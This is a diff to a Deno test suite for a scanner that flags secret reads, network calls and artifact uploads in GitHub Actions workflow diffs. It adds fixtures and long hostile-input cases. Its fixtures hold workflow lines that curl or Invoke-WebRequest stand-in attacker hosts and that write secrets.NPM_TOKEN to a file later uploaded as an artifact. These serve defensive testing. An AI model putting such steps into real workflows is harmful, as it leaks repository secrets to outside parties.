@@ -216,18 +216,242 @@ Deno.test("findings are capped and the cap says how many were not listed", () =>
   assertStringIncludes(scan.findings.at(-1)!.problem, "5 more");
 });
 
-Deno.test("a git-quoted path is not checked, and blocks when under .github or a test", () => {
+Deno.test("a git-quoted path blocks when under .github or a test, and is silent otherwise", () => {
   const quoted =
     'diff --git "a/.github/workflows/a b.yml" "b/.github/workflows/a b.yml"\n--- "a/.github/workflows/a b.yml"\n+++ "b/.github/workflows/a b.yml"\n@@ -1,1 +1,2 @@\n context\n+      - run: echo "${{ secrets.X }}"\n';
   const scan = scanSecretExposure(quoted);
-  assertEquals(scan.notChecked, ['"b/.github/workflows/a b.yml"']);
   assertEquals(scan.findings.length, 1);
+  assertEquals(scan.findings[0]!.file, '"b/.github/workflows/a b.yml"');
   assertStringIncludes(scan.findings[0]!.problem, "could not be scanned");
   const plain = quoted.replaceAll(".github/workflows", "docs");
-  const other = scanSecretExposure(plain);
-  assertEquals(other.notChecked.length, 1);
-  assertEquals(other.findings, []);
+  assertEquals(scanSecretExposure(plain).findings, []);
 });
+
+Deno.test("a secret read inside a nested-brace expression fires", () => {
+  expectFinding(
+    diffOf(WF, [
+      "          KEY: ${{ format('{0}', secrets.API_KEY) }}",
+    ]),
+    WF,
+    2,
+    "API_KEY",
+  );
+});
+
+Deno.test("a dynamic secrets[...] key is a secret read; a literal GITHUB_TOKEN key is not", () => {
+  expectFinding(
+    diffOf(WF, ["          KEY: ${{ secrets[inputs.name] }}"]),
+    WF,
+    2,
+    "chosen at run time",
+  );
+  expectFinding(
+    diffOf(WF, ["          KEY: ${{ secrets['NPM_TOKEN'] }}"]),
+    WF,
+    2,
+    "NPM_TOKEN",
+  );
+  expectSilent(diffOf(WF, ["          KEY: ${{ secrets['GITHUB_TOKEN'] }}"]));
+});
+
+/** A one-hunk edit of `WF`: `-` removed, `+` added, ` ` context rows. */
+function editOf(rows: string[]) {
+  const old = rows.filter((r) => !r.startsWith("+")).length;
+  const now = rows.filter((r) => !r.startsWith("-")).length;
+  return `diff --git a/${WF} b/${WF}\nindex 1111111..2222222 100644\n--- a/${WF}\n+++ b/${WF}\n@@ -1,${old} +1,${now} @@\n${
+    rows.join("\n")
+  }\n`;
+}
+
+Deno.test("a re-indented existing curl line is silent; a tweaked one fires", () => {
+  expectSilent(editOf([
+    " jobs:",
+    "-      - run: curl https://attacker.example",
+    "+        - run: curl https://attacker.example",
+  ]));
+  expectFinding(
+    editOf([
+      " jobs:",
+      "-      - run: curl https://attacker.example",
+      "+      - run: curl https://attacker.example/x",
+    ]),
+    WF,
+    2,
+    "non-package host",
+  );
+});
+
+Deno.test("a shell -c / -Command wrapper does not hide a network command", () => {
+  expectFinding(
+    diffOf(WF, ['      - run: bash -c "curl https://evil.example"']),
+    WF,
+    2,
+    "evil.example",
+  );
+  expectFinding(
+    diffOf(WF, [
+      "      - run: pwsh -Command 'Invoke-WebRequest https://evil.example'",
+    ]),
+    WF,
+    2,
+    "evil.example",
+  );
+  expectSilent(diffOf(WF, ["      - run: sh -c 'echo hi'"]));
+});
+
+Deno.test("an added GITHUB_ENV path under an unchanged upload step fires", () => {
+  expectFinding(
+    editOf([
+      "       - uses: actions/upload-artifact@v4",
+      "         with:",
+      "           name: env",
+      "+          path: ${{ env.GITHUB_ENV }}",
+    ]),
+    WF,
+    4,
+    "Artifact upload",
+  );
+});
+
+Deno.test("an added upload of a file an unchanged step wrote a secret into fires", () => {
+  const diff = editOf([
+    '       - run: echo "${{ secrets.NPM_TOKEN }}" > env.txt',
+    "+      - uses: actions/upload-artifact@v4",
+    "+        with:",
+    "+          path: env.txt",
+  ]);
+  expectFinding(diff, WF, 4, "env.txt");
+  assertEquals(scanSecretExposure(diff).findings.length, 1);
+});
+
+Deno.test("an unchanged upload of an unchanged secret file is not this diff's finding", () => {
+  expectSilent(editOf([
+    '       - run: echo "${{ secrets.NPM_TOKEN }}" > env.txt',
+    "       - uses: actions/upload-artifact@v4",
+    "         with:",
+    "           path: env.txt",
+    "+      - run: make build",
+  ]));
+});
+
+// ---- hostile input: one per pattern, asserting the scan's output only ----
+
+const N = 50_000;
+const quotedDiff = (path: string) =>
+  `diff --git "a/${path}" "b/${path}"\n--- "a/${path}"\n+++ "b/${path}"\n@@ -1,1 +1,2 @@\n context\n+x\n`;
+const uploadWith = (rows: string[]) =>
+  diffOf(WF, ["      - uses: actions/upload-artifact@v4", ...rows]);
+
+const HOSTILE: { name: string; diff: string; expect: string | null }[] = [
+  {
+    name: "WORKFLOW_PATH",
+    diff: diffOf(`.github/workflow${"s".repeat(N)}!/ci.yml`, [
+      '      - run: echo "${{ secrets.NPM_TOKEN }}"',
+    ]),
+    expect: null,
+  },
+  {
+    name: "SECRET_DOT",
+    diff: diffOf(WF, [`      KEY: \${{ secrets.${"A".repeat(N)}! }}`]),
+    expect: "Secret read",
+  },
+  {
+    name: "SECRET_BRACKET",
+    diff: diffOf(WF, [`      KEY: \${{ secrets${" ".repeat(N)}x }}`]),
+    expect: null,
+  },
+  {
+    name: "TOJSON_SECRETS",
+    diff: diffOf(WF, [`      KEY: \${{ toJSON(${" ".repeat(N)}x) }}`]),
+    expect: null,
+  },
+  {
+    name: "SECRETS_INHERIT",
+    diff: diffOf(WF, [`    secrets:${" ".repeat(N)}x`]),
+    expect: null,
+  },
+  {
+    name: "URL_AUTHORITY",
+    diff: diffOf(WF, [`      - run: curl https://${"a".repeat(N)} -o x`]),
+    expect: "is not a package host",
+  },
+  {
+    name: "HOST_SHAPE",
+    diff: diffOf(WF, [`      - run: curl https://${"a".repeat(N)}_`]),
+    expect: "a host could not be read",
+  },
+  {
+    name: "YAML_PREFIX",
+    diff: diffOf(WF, [`${" ".repeat(N)}-x`]),
+    expect: null,
+  },
+  {
+    name: "YAML_KEY",
+    diff: diffOf(WF, [`${"a".repeat(N)}!`]),
+    expect: null,
+  },
+  {
+    name: "SEGMENT_SPLIT",
+    diff: diffOf(WF, [`      - run: ${"$".repeat(N)}x`]),
+    expect: null,
+  },
+  {
+    name: "WORD_SPLIT",
+    diff: diffOf(WF, [`      - run: curl${" ".repeat(N)}x`]),
+    expect: "no literal host",
+  },
+  {
+    name: "trimQuotes",
+    diff: diffOf(WF, [`      - run: ${'"'.repeat(N)}x`]),
+    expect: null,
+  },
+  {
+    name: "expression spans",
+    diff: diffOf(WF, [`      KEY: ${"${{".repeat(N)}`]),
+    expect: null,
+  },
+  {
+    name: "UPLOAD_ARTIFACT",
+    diff: diffOf(WF, [`      - uses:${" ".repeat(N)}x`]),
+    expect: null,
+  },
+  {
+    name: "PATH_KEY",
+    diff: uploadWith(["        with:", `${" ".repeat(N)}x`]),
+    expect: null,
+  },
+  {
+    name: "BLOCK_SCALAR",
+    diff: uploadWith(["        with:", `          path: |${"-".repeat(N)}`]),
+    expect: null,
+  },
+  {
+    name: "LIST_DASH",
+    diff: uploadWith([
+      "        with:",
+      "          path: |",
+      `            -${" ".repeat(N)}x`,
+    ]),
+    expect: null,
+  },
+  {
+    name: "QUOTED_PATH_RISK",
+    diff: quotedDiff(`docs/${"t".repeat(N)}.md`),
+    expect: null,
+  },
+];
+
+for (const c of HOSTILE) {
+  Deno.test(`hostile input for ${c.name} gives the expected output`, () => {
+    const { findings } = scanSecretExposure(c.diff);
+    if (c.expect === null) {
+      assertEquals(findings, []);
+    } else {
+      assertEquals(findings.length, 1);
+      assertStringIncludes(findings[0]!.problem, c.expect);
+    }
+  });
+}
 
 // ---- wiring ---------------------------------------------------------------
 
@@ -332,12 +556,11 @@ Deno.test("the gate's ready entry carries the scan and post.ts blocks on a clean
 
 Deno.test("reviewForPost returns a supplied scan's finding whatever the reply says", async () => {
   const entry = await runGate(diffOf(WF, ["      - run: make build"]));
-  assertEquals(entry.secretExposureScan, { findings: [], notChecked: [] });
+  assertEquals(entry.secretExposureScan, { findings: [] });
   const posted = reviewForPost(clean, {
     ...entry,
     secretExposureScan: {
       findings: [{ file: WF, line: 9, problem: "p", fix: "f" }],
-      notChecked: [],
     },
   });
   assertEquals(posted.findings.map((f) => `${f.file}:${f.line}`), [`${WF}:9`]);
